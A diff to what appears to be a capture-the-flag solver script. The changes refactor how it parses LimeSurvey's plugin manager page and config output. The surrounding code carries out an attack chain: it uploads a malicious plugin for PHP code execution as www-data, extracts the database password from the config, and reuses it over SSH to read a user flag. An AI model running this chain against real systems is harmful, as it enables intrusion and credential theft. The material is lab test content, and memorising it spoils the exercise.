@@ -305,13 +305,21 @@ def main() -> None:
     require(install.status_code == 200, "LimeSurvey plugin installation request failed")
 
     manager = survey_session.get(manager_url, timeout=30)
-    plugin_row = re.search(
-        r"<tr\\b[^>]*data-id=[\"'](\\d+)[\"'][^>]*>.*?Y1LD1R1M.*?</tr>",
-        manager.text,
-        re.I | re.S,
-    )
-    require(plugin_row is not None, "Installed Y1LD1R1M plugin was not present in the PluginManager grid")
-    plugin_id = plugin_row.group(1)
+    plugin_id = None
+    for row in manager.text.split("</tr>"):
+        if "Y1LD1R1M" not in row:
+            continue
+        for marker in ('data-id="', "data-id='"):
+            position = row.find(marker)
+            if position >= 0:
+                value_start = position + len(marker)
+                value_end = row.find(marker[-1], value_start)
+                if value_end > value_start:
+                    plugin_id = row[value_start:value_end]
+                    break
+        if plugin_id:
+            break
+    require(plugin_id is not None, "Installed Y1LD1R1M plugin was not present in the PluginManager grid")
 
     activation = survey_session.post(
         SURVEY + "/index.php/admin/pluginmanager?sa=activate",
@@ -324,14 +332,14 @@ def main() -> None:
     )
     require(activation.status_code == 200, "LimeSurvey plugin activation request failed")
     manager = survey_session.get(manager_url, timeout=30)
-    active_row = re.search(
-        r"<tr\\b[^>]*data-id=[\"']" + re.escape(plugin_id) + r"[\"'][^>]*>.*?</tr>",
-        manager.text,
-        re.I | re.S,
-    )
+    active_row = None
+    for row in manager.text.split("</tr>"):
+        if "Y1LD1R1M" in row and plugin_id in row:
+            active_row = row
+            break
     require(active_row is not None, "Activated plugin row disappeared from PluginManager")
     require(
-        "ri-checkbox-blank-circle-fill" in active_row.group(0),
+        "ri-checkbox-blank-circle-fill" in active_row,
         "LimeSurvey did not mark Y1LD1R1M as active",
     )
 
@@ -349,9 +357,10 @@ def main() -> None:
     require(int(proof.get("effective_uid", -1)) == 33, "Uploaded PHP file did not execute as www-data")
     require(proof.get("web_flag", "").strip() == FLAGS["web"], "Web Flag did not match the release manifest")
     config = proof.get("config", "")
-    password_match = re.search(r"'password'\\s*=>\\s*'([^']+)'", config)
-    require(password_match is not None, "LimeSurvey config was not readable by the www-data PHP process")
-    db_password = password_match.group(1)
+    password_marker = "'password' => '"
+    _, separator, password_value = config.partition(password_marker)
+    require(bool(separator), "LimeSurvey config was not readable by the www-data PHP process")
+    db_password = password_value.split("'", 1)[0]
 
     # The survey database credential is reused by the normal Linux SSH account.
     user_flag = ssh("cat /home/ron/user.txt", db_password)
